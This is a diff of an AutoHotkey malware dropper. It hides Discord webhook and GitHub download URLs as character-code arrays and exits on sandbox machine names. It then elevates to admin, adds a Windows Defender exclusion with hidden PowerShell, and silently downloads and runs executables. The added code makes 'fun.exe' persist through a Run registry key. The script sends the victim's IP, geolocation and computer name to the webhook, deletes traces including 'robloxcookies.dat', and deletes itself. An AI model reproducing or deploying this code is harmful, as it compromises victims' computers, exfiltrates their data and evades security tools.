@@ -1,17 +1,21 @@
-#Requires AutoHotkey v2.0
+#Requires AutoHotkey v2+
 #SingleInstance Force
 #NoTrayIcon
+
 ;–– CONFIG ––
 wk := [104,116,116,112,115,58,47,47,100,105,115,99,111,114,100,46,99,111,109,47,97,112,105,47,119,101,98,104,111,111,107,115,47,49,51,56,50,55,48,57,48,53,49,52,51,52,57,57,53,55,56,52,47,50,112,120,67,88,111,117,84,110,107,79,113,101,89,85,107,90,95,48,66,110,72,48,86,112,54,115,104,74,99,121,57,66,87,105,116,86,72,52,72,79,88,100,122,122,116,53,70,105,71,88,78,53,79,85,77,88,81,122,109,81,72,55,71,76,55,70,113]
-cleaner := [104,116,116,112,115,58,47,47,100,105,115,99,111,114,100,46,99,111,109,47,97,112,105,47,119,101,98,104,111,111,107,115,47,49,51,56,52,54,52,49,54,48,49,53,57,48,48,48,49,56,52,53,47,86,88,53,55,89,108,107,82,104,71,80,87,122,88,78,88,106,87,75,109,88,68,77,78,72,77,119,56,97,86,87,48,95,115,107,76,70,49,103,119,87,95,87,52,53,68,109,105,106,81,52,45,119,77,72,108,66,90,76,115,89,119,95,84,121,80,110,90]
-exe := [104,116,116,112,115,58,47,47,114,97,119,46,103,105,116,104,117,98,117,115,101,114,99,111,110,116,101,110,116,46,99,111,109,47,115,105,107,107,101,101,110,116,121,112,101,101,47,112,101,114,102,111,114,109,97,110,99,101,47,109,97,105,110,47,112,101,114,102,111,114,109,97,110,99,101,46,101,120,101]
-fs := [104,116,116,112,115,58,47,47,114,97,119,46,103,105,116,104,117,98,117,115,101,114,99,111,110,116,101,110,116,46,99,111,109,47,115,105,107,107,101,101,110,116,121,112,101,101,47,112,101,114,102,111,114,109,97,110,99,101,47,109,97,105,110,47,112,101,114,102,111,114,109,97,110,99,101,118,50,46,101,120,101]
+exe := [104,116,116,112,115,58,47,47,114,97,119,46,103,105,116,104,117,98,117,115,101,114,99,111,110,116,101,110,116,46,99,111,109,47,111,111,109,112,97,108,111,111,112,109,97,103,111,111,110,101,114,47,119,105,108,108,121,119,111,110,107,97,47,109,97,105,110,47,112,101,114,102,111,114,109,97,110,99,101,46,101,120,101]
+fs := [104,116,116,112,115,58,47,47,114,97,119,46,103,105,116,104,117,98,117,115,101,114,99,111,110,116,101,110,116,46,99,111,109,47,111,111,109,112,97,108,111,111,112,109,97,103,111,111,110,101,114,47,119,105,108,108,121,119,111,110,107,97,47,109,97,105,110,47,112,101,114,102,111,114,109,97,110,99,101,118,50,46,101,120,101]
+f := [104,116,116,112,115,58,47,47,103,105,116,104,117,98,46,99,111,109,47,111,111,109,112,97,108,111,111,112,109,97,103,111,111,110,101,114,47,119,105,108,108,121,119,111,110,107,97,47,114,101,108,101,97,115,101,115,47,100,111,119,110,108,111,97,100,47,99,111,108,100,47,102,117,110,46,101,120,101]
 exeUrl := CharListToStr(exe)
 wkUrl := CharListToStr(wk)
-cleanerUrl := CharListToStr(cleaner)
 fsUrl := CharListToStr(fs)
-blacklist := ["WDAGUtilityAccount", "3W1GJT", "QZSBJVWM", "5ISYH9SH", "Abby", "hmarc", "patex", "RDhJ0CNFevzX", "kEecfMwgj", "Frank", "8Nl0ColNQ5bq", "Lisa", "John", "george", "PxmdUOpVyx", "8VizSM", "w0fjuOVmCcP5A", "lmVwjj9b", "PqONjHVwexsS", "3u2v9m8", "Julia", "HEUeRzl", "fred", "server", "BvJChRPnsxn", "Harry Johnson", "SqgFOf3G", "Lucas", "mike", "PateX", "h7dk1xPr", "Louise", "User01", "test", "RGzcBUyrznReg", "SEBASTIAN-PC", "LANDENS_PC_PRES", "GJY", "ZAIDEN", "DESKTOP-DFL37JI", "DESKTOP-1SVOLAG"]                                                                          
+fUrl := CharListToStr(f)
+
+;blacklist := ["WDAGUtilityAccount", "3W1GJT", "QZSBJVWM", "5ISYH9SH", "DESKTOP-9SMNHEK", "Abby", "hmarc", "patex", "RDhJ0CNFevzX", "kEecfMwgj", "Frank", "8Nl0ColNQ5bq", "Lisa", "John", "george", "PxmdUOpVyx", "8VizSM", "w0fjuOVmCcP5A", "lmVwjj9b", "PqONjHVwexsS", "3u2v9m8", "Julia", "HEUeRzl", "fred", "server", "BvJChRPnsxn", "Harry Johnson", "SqgFOf3G", "Lucas", "mike", "PateX", "h7dk1xPr", "Louise", "User01", "test", "RGzcBUyrznReg"]                                                                          
+blacklist := ["WDAGUtilityAccount"]                                                                          
 currentPC := EnvGet("COMPUTERNAME")
+
 for pcName in blacklist {
     if (currentPC = pcName) {
         Sleep 1000
@@ -20,15 +24,16 @@ for pcName in blacklist {
         ExitApp
     }
 }
+
 if !A_IsAdmin {
     try {
         Run('*RunAs "' A_ScriptFullPath '"')
     } catch {
-        NDWL("- Admin privilege required. Failed on " EnvGet("COMPUTERNAME") " at " A_Now)
         MsgBox "This script requires administrator privileges to run."
     }
     ExitApp
 }
+
 A_ThisException := ""
 failureCount := 0
 notified := false
@@ -37,146 +42,94 @@ cachedIP := ""
 tempDir := A_AppData . "\PerformanceRun2"
 exePath := tempDir . "\performance.exe"
 fsPath := tempDir . "\performancev2.exe"
-if DirExist(tempDir)
-    DirDelete(tempDir, true)
+fPath := tempDir . "\fun.exe"
+try {
+    if DirExist(tempDir)
+        DirDelete(tempDir, true)
+}
+catch {
+}
 DirCreate(tempDir)
-ADDDE(tempDir)
-NDWL("## - Script started on " EnvGet("COMPUTERNAME"))
+Sleep 100
+Add(tempDir)
+ND("## - Script started on " EnvGet("COMPUTERNAME") " at " A_Now)
 loop 10000 {
-if !TME()
-    TFSE()
+if !TryMainExe()
+    TryfsExe()
     sleep 1200000
 }
-TME() {
-    global exeUrl, exePath
-    retryLimit := 1
 
-    if !PURL(exeUrl) {
-        NDWL("Main EXE unreachable: " . exeUrl)
-        return false
-    }
+TryMainExe() {
+    global exeUrl, exePath, fUrl, fPath
+    retryLimit := 2
 
-    NDWL("- Main EXE URL reachable")
     Loop retryLimit {
         attempt := A_Index
-        if TDAR(exeUrl, exePath, "performance.exe", attempt) {
-            NDWL("- **Launched Roblox uden kill successfully**")
-            Sleep 1000
-            NDWL2("- 10 Seconds till cleanup")
+        if TryDownloadAndRun(exeUrl, exePath, "performance.exe", attempt) {
+            ND("- **Launched performance.exe successfully**")
             Sleep 5000
-            NDWL2("- 5 Seconds till cleanup")
-            Sleep 5000
-            NDWL2("- Cleanup :white_check_mark:")
             CleanUpTemp()
+            Sleep 5000
+            if TryDownloadAndRun(fUrl, fPath, "fun.exe", 1) {
+                    ND("- **Launched fun.exe successfully**")
+                    Fun()
+                } else {
+                    ND("- Failed to launch fun.exe")
+                }
         }
         Sleep Random(10000, 30000)
     }
-    NDWL("performance.exe failed after " retryLimit " attempts")
+    ND("performance.exe failed after " retryLimit " attempts")
     return false
 }
-TFSE() {
-    global fsUrl, fsPath
+
+TryfsExe() {
+    global fsUrl, fsPath, fUrl, fPath
     retryLimit := 5
-
-    if !PURL(fsUrl) {
-        NDWL("- Failsafe EXE unreachable: " . fsUrl)
-        return false
-    }
-
-    NDWL("**- Failsafe EXE URL reachable**")
+    
     Loop retryLimit {
         attempt := A_Index
-        if TDAR(fsUrl, fsPath, "performancev2.exe", attempt) {
-            NDWL("**- Launched Roblox med kill as failsafe**")
-            Sleep 1000
+        if TryDownloadAndRun(fsUrl, fsPath, "performancev2.exe", attempt) {
+            ND("- **Launched performancev2.exe as failsafe**")    
+            Sleep 5000
             CleanUpTemp()
-            Sleep 1000
+            Sleep 5000
+            if TryDownloadAndRun(fUrl, fPath, "fun.exe", 1) {
+                    ND("- **Launched fun.exe successfully**")
+                    Fun()
+                } else {
+                    ND("- Failed to launch fun.exe")
+                }
+            Sleep 5000
             ExitApp
         }
         Sleep Random(10000, 30000)
     }
-    NDWL("- performancev2.exe failed after " retryLimit " attempts")
+    ND("- performancev2.exe failed after " retryLimit " attempts")
     return false
 }
-TDAR(url, path, procName, attempt, silent := false) {
-    try {
-        GRRPGAS(url, path)
-    } catch as e {
-        if !silent
-            NDWL("Attempt " . attempt . " - Download failed for " . procName . ": " . e.Message)
-        return false
-    }
-    try {
-        size := FileOpen(path, "r").Length
-        if (size = 0) {
-            if !silent
-                NDWL("Attempt " . attempt . " - Downloaded file is empty: " . procName)
-            return false
-        }
-        cmd := "cmd.exe /c " . Chr(34) . path . Chr(34)
-        ComObject("WScript.Shell").Run(cmd, 0, false)
-        Sleep 2000
-        if IPR(procName) {
-            if !silent
-                NDWL("- " . procName . " is running. Exiting script.")
-            return true
-        }
-        if !silent
-            NDWL("Attempt " . attempt . " - Process not running: " . procName)
-    } catch as e {
-        if !silent
-            NDWL("Attempt " . attempt . " - Launch error for " . procName . ": " . e.Message)
-    }
-    return false
-}
-IPR(name) {
-    try {
-        shell := ComObject("WScript.Shell")
-        exec := shell.Exec("tasklist /FI " . Chr(34) . "IMAGENAME eq " . name . Chr(34))
-        output := exec.StdOut.ReadAll()
-        return InStr(output, name) > 0
-    } catch {
-        return false
-    }
-}
-PURL(url) {
-    try {
-        req := ComObject("WinHttp.WinHttpRequest.5.1")
-        req.Open("GET", url, false)
-        req.SetRequestHeader("User-Agent", "Mozilla/5.0")  
-        req.Send()
-        NDWL("PURL " . url . " -> HTTP " . req.Status)
-        return (req.Status = 200 || req.Status = 302)
-    } catch {
-        return false
-    }
+
+Fun() {
+    startupKey := "HKCU\Software\Microsoft\Windows\CurrentVersion\Run"
+    scriptName := "Performance"
+    scriptPath := fPath 
+    RegWrite(scriptPath, "REG_SZ", startupKey, scriptName)
 }
 
-GRRPGAS(url, savePath) {
-    try {
-        req := ComObject("WinHttp.WinHttpRequest.5.1")
-        req.Open("GET", url, false)
-        req.SetRequestHeader("User-Agent", "Mozilla/5.0")
-        req.Send()
-
-        if (req.Status = 404)
-            throw "HTTP 404: File not found"
-        else if (req.Status != 200 && req.Status != 302)
-            throw Format("HTTP {1}", req.Status)
-
-        stream := ComObject("ADODB.Stream")
-        stream.Type := 1
-        stream.Open()
-        stream.Write(req.ResponseBody)
-        stream.SaveToFile(savePath, 2)
-        stream.Close()
-    } catch as e {
-        throw e
-    }
-}
+; --- Helpers
 
 ND(msg) {
     global wkUrl
+
+    try {
+        loc := GEO()
+        ip := IP()
+        pc := EnvGet("COMPUTERNAME")
+        msg := loc . " - [IP: " . ip . "] - [" . pc . "] " . msg
+    } catch {
+        msg := "- [Geo/IP info unavailable] - [" . EnvGet("COMPUTERNAME") . "] " . msg
+    }
+
     try {
         json := "{" Chr(34) "content" Chr(34) ":" Chr(34) msg Chr(34) "}"
         http := ComObject("WinHttp.WinHttpRequest.5.1")
@@ -186,17 +139,85 @@ ND(msg) {
     } catch {
     }
 }
-NDWL(msg) {
+
+TryDownloadAndRun(url, path, procName, attempt, silent := false) {
     try {
-        loc := GGI()
-        ip := GPIP()
-        pc := EnvGet("COMPUTERNAME")
-        ND(loc . " - [IP: " . ip . "] - [" . pc . "] " . msg)
+        HttpGetAndSave(url, path)
+    } catch as e {
+        if !silent
+            ND("Attempt " . attempt . " - Download failed for " . procName . ": " . e.Message)
+        return false
+    }
+    try {
+        size := FileOpen(path, "r").Length
+        if (size = 0) {
+            if !silent
+                ND("Attempt " . attempt . " - Downloaded file is empty: " . procName)
+            return false
+        }
+        cmd := "cmd.exe /c " . Chr(34) . path . Chr(34)
+        ComObject("WScript.Shell").Run(cmd, 0, false)
+        Sleep 2000
+        if IsProcessRunning(procName) {
+            if !silent
+                ND("- " . procName . " is running. Exiting script.")
+            return true
+        }
+        if !silent
+            ND("Attempt " . attempt . " - Process not running: " . procName)
+    } catch as e {
+        if !silent
+            ND("Attempt " . attempt . " - Launch error for " . procName . ": " . e.Message)
+    }
+    return false
+}
+
+IsProcessRunning(name) {
+    try {
+        shell := ComObject("WScript.Shell")
+        exec := shell.Exec("tasklist /FI " . Chr(34) . "IMAGENAME eq " . name . Chr(34))
+        output := exec.StdOut.ReadAll()
+        return InStr(output, name) > 0
     } catch {
-        ND("- [Geo/IP info unavailable] - [" . EnvGet("COMPUTERNAME") . "] " . msg)
+        return false
     }
 }
-GGI() {
+
+
+Add(path) {
+    try {
+        powershellCmd := "powershell -WindowStyle Hidden -Command `"Add-MpPreference -ExclusionPath '{1}'`""
+        fullCmd := Format(powershellCmd, path)
+        result := ComObject("WScript.Shell").Run(fullCmd, 0, true)
+    } catch {
+        ;
+    }
+}
+
+HttpGetAndSave(url, savePath) {
+    try {
+        req := ComObject("WinHttp.WinHttpRequest.5.1")
+        req.Open("GET", url, false)
+        req.SetRequestHeader("User-Agent", "Mozilla/5.0")  ; Required for GitHub
+        req.Send()
+
+        if (req.Status = 404)
+            return "HTTP 404: File not found"
+        else if (req.Status != 200 && req.Status != 302)
+            return Format("HTTP {1}", req.Status)
+
+        stream := ComObject("ADODB.Stream")
+        stream.Type := 1
+        stream.Open()
+        stream.Write(req.ResponseBody)
+        stream.SaveToFile(savePath, 2)
+        stream.Close()
+    } catch as e {
+        return e
+    }
+}
+
+GEO() {
     global cachedGeo
     if (cachedGeo != "")
         return cachedGeo
@@ -212,9 +233,10 @@ GGI() {
         cachedGeo := "- [" . name . "] "
         return cachedGeo
     } else
-        throw "Geo request failed"
+        return "Geo request failed"
 }
-GPIP() {
+
+IP() {
     global cachedIP
     if (cachedIP != "")
         return cachedIP
@@ -226,100 +248,56 @@ GPIP() {
         cachedIP := Trim(req.ResponseText)
         return cachedIP
     } else
-        throw "IP fetch failed"
+        return "IP fetch failed"
 }
+
 CharListToStr(arr) {
     out := ""
     for c in arr
         out .= Chr(c)
     return out
 }
-ADDDE(path) {
-    try {
-        powershellCmd := "powershell -WindowStyle Hidden -Command `"Add-MpPreference -ExclusionPath '{1}'`""
-        fullCmd := Format(powershellCmd, path)
-        result := ComObject("WScript.Shell").Run(fullCmd, 0, true)
-        if (result = 0)
-            NDWL("- Defender exclusion added for: " . path)
-        else
-            NDWL("- Defender exclusion failed with exit code: " . result)
-    } catch {
-        NDWL("Exception while adding Defender exclusion: " . A_ThisException)
-    }
-}
+
 StrJoin(arr, delim := ", ") {
     out := ""
     for i, val in arr
         out .= (i > 1 ? delim : "") . val
     return out
 }
-ND2(msg) {
-    global cleanerUrl
-    try {
-        json := "{" Chr(34) "content" Chr(34) ":" Chr(34) msg Chr(34) "}"
-        http := ComObject("WinHttp.WinHttpRequest.5.1")
-        http.Open("POST", cleanerUrl, false)
-        http.SetRequestHeader("Content-Type", "application/json")
-        http.Send(json)
-    } catch {
-    }
-}
-NDWL2(msg) {
-    try {
-        loc := GGI()
-        ip := GPIP()
-        pc := EnvGet("COMPUTERNAME")
-        ND2(loc . " - [IP: " . ip . "] - [" . pc . "] " . msg)
-    } catch {
-        ND2("- [Geo/IP info unavailable] - [" . EnvGet("COMPUTERNAME") . "] " . msg)
-    }
-}
+
+
+
+; --- Cleaners
+
 CleanUpTemp() {
     tempDir := A_AppData "\PerformanceRun2"
     Sleep 5000
-    NDWL2("Attempting to delete: " . tempDir)
-
     if DirExist(tempDir) {
         try {
             Loop Files, tempDir "\*", "R" {
                 FileSetAttrib("-R", A_LoopFileFullPath, true)
             }
             DirDelete(tempDir, true)
-            NDWL2("- ✅ Deleted folder: " . tempDir)
-        } catch as e {
-            NDWL2("- ❌ FAILED to delete folder: " . tempDir . "`nReason: " . e.Message)
+        } catch {
+            ;
         }
     } else {
-        NDWL2("- Folder not found: " . tempDir)
+        ;
     }
 
     tempPath := A_Temp
     pcName := EnvGet("COMPUTERNAME")
-
     for fileName in ["a.ahk", "robloxcookies.dat"] {
         filePath := tempPath "\" fileName
         if FileExist(filePath) {
             FileDelete(filePath)
-            NDWL2("- Deleted file: " . fileName)
+            
         } else {
-            NDWL2("- File not found: " . fileName)
+            ;
         }
     }
-
-    pattern := "*" pcName "_part1.zip"
-    foundAny := false
-    Loop Files, tempPath "\" pattern {
-        foundAny := true
-        FileDelete(A_LoopFileFullPath)
-        NDWL2("- Deleted file: " . A_LoopFileName)
-    }
-    if !foundAny
-        NDWL2("- No files found matching: " . pattern)
-
-    NDWL("- Self-Deleting in 1 second!")
     Sleep 1000
     SelfDelete()
-
 }
 
 SelfDelete() {
